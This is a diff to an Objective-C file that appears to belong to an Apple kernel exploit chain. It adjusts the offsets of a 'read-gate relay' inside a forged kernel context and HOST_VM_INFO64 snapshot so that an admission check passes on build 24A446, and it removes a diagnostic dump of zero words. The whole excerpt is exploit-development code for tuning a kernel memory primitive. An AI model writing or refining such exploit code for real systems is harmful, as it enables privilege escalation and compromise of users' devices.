@@ -3309,7 +3309,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                    self.slide, &relay) ||
             __builtin_add_overflow(relay, _profile->hostVMInfo64Size,
                                    &relayEnd) ||
-            __builtin_add_overflow(relay, 0x28ULL, &aux) ||
+            // aux + 0x48 is the H11 admission count.  +0x28 used to point it
+            // at relay +0x70 (the live swapins counter on 24A446); +0x58
+            // points it at relay +0xa0, the naturally-zero tail of the
+            // HOST_VM_INFO64 snapshot.
+            __builtin_add_overflow(relay, 0x58ULL, &aux) ||
             aux + 0x4c > relayEnd) {
             return [self fail:@"H11 read-gate relay is outside HOST_VM_INFO64"
                              code:31 error:error];
@@ -3588,25 +3592,15 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
     }
     if (h12NativeReadCarrier) {
-        // The H11 consumer reads its admission count from aux + 0x48. Point
-        // aux at the owned relay's naturally zero +0x70 word, which is part
-        // of the stable HOST_VM_INFO64 snapshot, rather than relying on an
-        // unobservable write into the forged context.
-        uint32_t gateCount = Read32(relayBefore, 0x70);
-        // Diagnostic: dump the zero 32-bit words of the relay so the correct
-        // naturally-zero admission slot can be identified on this build
-        // (+0x70 is the live swapins counter on 24A446, not zero).
-        NSMutableArray<NSString *> *zeroWords = [NSMutableArray array];
-        for (NSUInteger off = 0; off + 4 <= relayBefore.length; off += 4) {
-            if (Read32(relayBefore, off) == 0) {
-                [zeroWords addObject:[NSString stringWithFormat:@"0x%lx",
-                    (unsigned long)off]];
-            }
-        }
+        // The H11 consumer reads its admission count from aux + 0x48.  aux
+        // now points at relay +0x58, so the admission slot is relay +0xa0,
+        // the naturally-zero tail of the HOST_VM_INFO64 snapshot (the old
+        // +0x70 slot is the live swapins counter on 24A446).
+        uint32_t gateCount = Read32(relayBefore, 0xa0);
         [self emit:[NSString stringWithFormat:
-            @"H12_COUNT relay=%@ aux=%@ count=0x%08x accepted=%d zero_words=[%@]",
-            Hex64(relay), Hex64(relay + 0x28), gateCount,
-            gateCount <= 0x100, [zeroWords componentsJoinedByString:@","]]];
+            @"H12_COUNT relay=%@ aux=%@ count=0x%08x accepted=%d",
+            Hex64(relay), Hex64(relay + 0x58), gateCount,
+            gateCount <= 0x100]];
         if (gateCount > 0x100) {
             NSError *ignored = nil;
             if (!_readPrimeOnly) {
